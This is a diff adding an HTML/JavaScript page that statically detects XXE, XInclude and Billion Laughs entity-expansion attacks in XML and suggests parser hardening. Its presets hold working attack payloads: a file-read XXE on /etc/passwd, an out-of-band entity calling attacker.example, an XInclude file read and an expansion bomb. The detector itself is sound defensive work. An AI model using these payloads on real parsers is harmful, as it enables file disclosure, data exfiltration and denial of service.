@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>XXE & Billion Laughs XML Entity Security Debugger</title>
+<style>
+  :root { --bg:#0b1020; --panel:#131b31; --accent:#f43f5e; --ok:#10b981; --warn:#f59e0b; --text:#e2e8f0; --muted:#94a3b8; }
+  * { box-sizing:border-box; }
+  body { margin:0; background:var(--bg); color:var(--text); font-family:system-ui,-apple-system,sans-serif; }
+  header { padding:14px 22px; background:var(--panel); border-bottom:1px solid #1e293b; display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:8px; }
+  header h1 { margin:0; font-size:1.15rem; color:var(--accent); }
+  main { max-width:1100px; margin:18px auto; padding:0 16px; display:grid; grid-template-columns:1fr 1fr; gap:16px; }
+  @media(max-width:860px){ main{ grid-template-columns:1fr; } }
+  .card { background:var(--panel); border:1px solid #1e293b; border-radius:12px; padding:16px; }
+  textarea { width:100%; height:280px; background:#070b16; color:#e2e8f0; border:1px solid #334155; border-radius:8px; padding:10px; font-family:ui-monospace,monospace; font-size:0.82rem; resize:vertical; }
+  .btn-row { display:flex; gap:7px; flex-wrap:wrap; margin:10px 0; }
+  button { background:#1e293b; color:var(--text); border:1px solid #334155; padding:7px 11px; border-radius:6px; cursor:pointer; font-size:0.82rem; }
+  button:hover { border-color:var(--accent); color:var(--accent); }
+  .finding { background:#0f172a; border-radius:8px; padding:10px 12px; margin-bottom:8px; border-left:4px solid var(--warn); font-size:0.84rem; }
+  .finding.CRITICAL { border-left-color:#ef4444; }
+  .finding.HIGH { border-left-color:#f97316; }
+  .finding.MEDIUM { border-left-color:#eab308; }
+  .badge { display:inline-block; padding:2px 7px; border-radius:4px; font-size:0.72rem; font-weight:700; margin-right:6px; background:#1e293b; }
+  .safe { border-left:4px solid var(--ok); background:#0f172a; padding:12px; border-radius:8px; color:#86efac; }
+  pre { background:#070b16; padding:10px; border-radius:8px; overflow-x:auto; font-size:0.78rem; color:#cbd5e1; }
+</style>
+</head>
+<body>
+<header>
+  <h1>XXE &amp; Billion Laughs XML Entity Security Debugger</h1>
+  <span style="font-size:0.82rem;color:#94a3b8;">Static Offline Analyzer (V3) · CWE-611 / CWE-776 · XSS-Safe UI, CDATA/UTF-16 Normalization &amp; Parameter-Entity Expansion</span>
+</header>
+<main>
+  <section class="card">
+    <div class="btn-row">
+      <button data-preset="file">File Read XXE</button>
+      <button data-preset="oob">Blind OOB Parameter Entity</button>
+      <button data-preset="laughs">Billion Laughs DoS</button>
+      <button data-preset="xinclude">XInclude Vector</button>
+      <button data-preset="safe">Safe XML</button>
+    </div>
+    <textarea id="xmlInput"></textarea>
+    <div class="btn-row"><button id="btnAnalyze" style="border-color:#f43f5e;color:#fda4af;">Analyze XML Payload</button></div>
+    <h4 style="margin:12px 0 6px;color:#94a3b8;font-size:0.85rem;">Recommended Hardening (Java / Python / libxml2)</h4>
+    <pre>Java:   dbf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+Python: import defusedxml.ElementTree as ET
+libxml2: xmlReadMemory(buf, len, url, NULL, XML_PARSE_NONET);</pre>
+  </section>
+  <section class="card">
+    <h3 style="margin-top:0;font-size:1rem;">Security Findings &amp; Expansion Analysis</h3>
+    <div id="summary" style="font-size:0.84rem;color:#94a3b8;margin-bottom:10px;"></div>
+    <div id="results"></div>
+  </section>
+</main>
+<script>
+const PRESETS = {
+  file: `<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM "file:///etc/passwd">\n]>\n<user><name>&xxe;</name></user>`,
+  oob: `<?xml version="1.0"?>\n<!DOCTYPE data [\n  <!ENTITY % remote SYSTEM "http://attacker.example/evil.dtd">\n  %remote;\n]>\n<data>&send;</data>`,
+  laughs: `<?xml version="1.0"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol "lol">\n  <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">\n  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">\n  <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">\n  <!ENTITY lol5 "&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;">\n]>\n<lolz>&lol5;</lolz>`,
+  xinclude: `<root xmlns:xi="http://www.w3.org/2001/XInclude">\n  <xi:include parse="text" href="file:///etc/hostname"/>\n</root>`,
+  safe: `<?xml version="1.0" encoding="UTF-8"?>\n<order id="1042"><item sku="BK-01" qty="2"/></order>`
+};
+
+function escapeHtml(s) {
+  return String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;').replace(/'/g, '&#39;');
+}
+
+function normalizeEncoding(raw) {
+  let s = String(raw || '');
+  // Strip UTF-8/UTF-16 BOM and normalize NUL-interleaved UTF-16 payloads
+  if (s.startsWith('\uFEFF') || s.startsWith('\xFF\xFE') || s.startsWith('\xFE\xFF')) {
+    s = s.replace(/^(\uFEFF|\xFF\xFE|\xFE\xFF)/, '');
+  }
+  if (s.includes('\x00')) s = s.replace(/\x00/g, '');
+  return s;
+}
+
+function analyzeXXE(rawXml) {
+  const findings = [];
+  const xml = normalizeEncoding(rawXml);
+  // Strip CDATA sections and XML comments to prevent false positives
+  const clean = xml.replace(/<!\[CDATA\[[\s\S]*?\]\]>/g, '').replace(/<!--[\s\S]*?-->/g, '');
+
+  if (/<!DOCTYPE\s+[^\s\[>]+\s+(SYSTEM|PUBLIC)\s+["']/i.test(clean)) {
+    findings.push({ id:'XXE-001', sev:'CRITICAL', title:'External DTD Subset in DOCTYPE (SYSTEM/PUBLIC)', detail:'Parser may fetch remote DTD over HTTP/FTP/file leading to SSRF or OOB exfiltration.' });
+  } else if (/<!DOCTYPE\b/i.test(clean)) {
+    findings.push({ id:'XXE-002', sev:'MEDIUM', title:'DTD Declaration Present (<!DOCTYPE>)', detail:'Disable DOCTYPE declarations whenever DTDs are not strictly required.' });
+  }
+
+  const extEntityRe = /<!ENTITY\s+(%\s+)?([A-Za-z_][\w.-]*)\s+(SYSTEM|PUBLIC)\s+(?:(?:"[^"]*"|'[^']*')\s+)?(?:"([^"]+)"|'([^']+)')/gi;
+  let m;
+  while ((m = extEntityRe.exec(clean)) !== null) {
+    const isParam = Boolean(m[1]), name = m[2], kind = m[3].toUpperCase(), uri = m[4] || m[5] || '';
+    const dangerous = /^(file|php|expect|gopher|ftp|jar|netdoc|dict|http|https):/i.test(uri);
+    findings.push({
+      id: isParam ? 'XXE-003' : 'XXE-004', sev: 'CRITICAL',
+      title: isParam ? `External Parameter Entity %${name} (${kind})` : `External General Entity &${name}; (${kind})`,
+      detail: `References external URI "${uri}"${dangerous ? ' (high-risk scheme)' : ''}.`
+    });
+  }
+
+  if (/<\s*(?:[A-Za-z_][\w.-]*:)?include\b[^>]*\bhref\s*=\s*(?:"[^"]+"|'[^']+')/i.test(clean) && /2001\/XInclude/i.test(clean)) {
+    findings.push({ id:'XXE-005', sev:'HIGH', title:'XInclude External File Inclusion', detail:'Detected xi:include with href under W3C XInclude namespace.' });
+  }
+
+  // Separate maps for general (&name;) and parameter (%name;) internal entities
+  const genEntities = {}, paramEntities = {};
+  const intRe = /<!ENTITY\s+(%\s+)?([A-Za-z_][\w.-]*)\s+(?:"([^"]*)"|'([^']*)')\s*>/gi;
+  while ((m = intRe.exec(clean)) !== null) {
+    const val = m[3] !== undefined ? m[3] : (m[4] || '');
+    if (m[1]) paramEntities[m[2]] = val;
+    else genEntities[m[2]] = val;
+  }
+
+  function makeExpander(map, sigil) {
+    const memo = {};
+    const refRe = sigil === '%' ? /%([A-Za-z_][\w.-]*);/g : /&([A-Za-z_][\w.-]*);/g;
+    function expand(name, stack = new Set()) {
+      if (stack.has(name)) return Infinity;
+      if (name in memo) return memo[name];
+      const val = map[name];
+      if (val === undefined) return 0;
+      stack.add(name);
+      let total = val.length;
+      const refs = val.match(refRe) || [];
+      for (const ref of refs) {
+        const rname = ref.slice(1, -1);
+        if (rname in map) {
+          const childLen = expand(rname, stack);
+          if (!Number.isFinite(childLen)) { stack.delete(name); return Infinity; }
+          total += childLen - ref.length;
+          if (total > 1e9) { total = 1e9; break; }
+        }
+      }
+      stack.delete(name);
+      memo[name] = total;
+      return total;
+    }
+    return expand;
+  }
+
+  const expandGen = makeExpander(genEntities, '&');
+  const expandParam = makeExpander(paramEntities, '%');
+
+  let maxExp = 0, maxEnt = '', hasCycle = false;
+  for (const name of Object.keys(genEntities)) {
+    const sz = expandGen(name);
+    if (!Number.isFinite(sz)) { hasCycle = true; maxEnt = '&' + name + ';'; }
+    else if (sz > maxExp) { maxExp = sz; maxEnt = '&' + name + ';'; }
+  }
+  for (const name of Object.keys(paramEntities)) {
+    const sz = expandParam(name);
+    if (!Number.isFinite(sz)) { hasCycle = true; maxEnt = '%' + name + ';'; }
+    else if (sz > maxExp) { maxExp = sz; maxEnt = '%' + name + ';'; }
+  }
+
+  // Count body general entity references outside DOCTYPE + parameter entity references inside DOCTYPE
+  const bodyOnly = clean.replace(/<!DOCTYPE[\s\S]*?\]\s*>/gi, '');
+  let docExpanded = clean.length;
+  for (const r of (bodyOnly.match(/&([A-Za-z_][\w.-]*);/g) || [])) {
+    const k = r.slice(1, -1);
+    if (k in genEntities) {
+      const sz = expandGen(k);
+      if (!Number.isFinite(sz)) hasCycle = true;
+      else docExpanded = Math.min(1e9, docExpanded + sz);
+    }
+  }
+  const dtdBlocks = (clean.match(/<!DOCTYPE[\s\S]*?\]\s*>/gi) || []).join('\n').replace(/<!ENTITY[\s\S]*?>/gi, '');
+  for (const r of (dtdBlocks.match(/%([A-Za-z_][\w.-]*);/g) || [])) {
+    const k = r.slice(1, -1);
+    if (k in paramEntities) {
+      const sz = expandParam(k);
+      if (!Number.isFinite(sz)) hasCycle = true;
+      else docExpanded = Math.min(1e9, docExpanded + sz);
+    }
+  }
+  const factor = clean.length > 0 ? Math.max(docExpanded, maxExp) / clean.length : 1;
+
+  if (hasCycle) {
+    findings.push({ id:'XXE-006', sev:'CRITICAL', title:'Cyclic Internal Entity Reference', detail:`Recursive entity loop detected at ${maxEnt} causing parser DoS.` });
+  } else if (factor >= 20 || Math.max(docExpanded, maxExp) >= 100000) {
+    findings.push({ id:'XXE-007', sev:'HIGH', title:'Entity Expansion Bomb (Billion Laughs / Quadratic Blowup)', detail:`Entity ${maxEnt} expands to ~${maxExp.toLocaleString()} bytes (est. ${factor.toFixed(1)}×).` });
+  }
+
+  return { findings, entityCount: Object.keys(genEntities).length + Object.keys(paramEntities).length, maxExp: hasCycle ? Infinity : maxExp, factor };
+}
+
+const xmlInput = document.getElementById('xmlInput'), resultsEl = document.getElementById('results'), summaryEl = document.getElementById('summary');
+function run() {
+  const res = analyzeXXE(xmlInput.value);
+  summaryEl.textContent = `Findings: ${res.findings.length} · Internal Entities: ${res.entityCount} · Est. Expansion Factor: ${res.factor.toFixed(1)}×`;
+  resultsEl.innerHTML = res.findings.length === 0
+    ? `<div class="safe">No XXE, XInclude, or Entity Expansion vectors detected.</div>`
+    : res.findings.map(f => `<div class="finding ${escapeHtml(f.sev)}"><span class="badge">${escapeHtml(f.sev)}</span><strong>${escapeHtml(f.id)}: ${escapeHtml(f.title)}</strong><div style="margin-top:4px;color:#cbd5e1;">${escapeHtml(f.detail)}</div></div>`).join('');
+}
+document.querySelectorAll('[data-preset]').forEach(b => b.addEventListener('click', () => { xmlInput.value = PRESETS[b.dataset.preset]; run(); }));
+document.getElementById('btnAnalyze').addEventListener('click', run);
+xmlInput.value = PRESETS.file; run();
+</script>
+</body>
+</html>
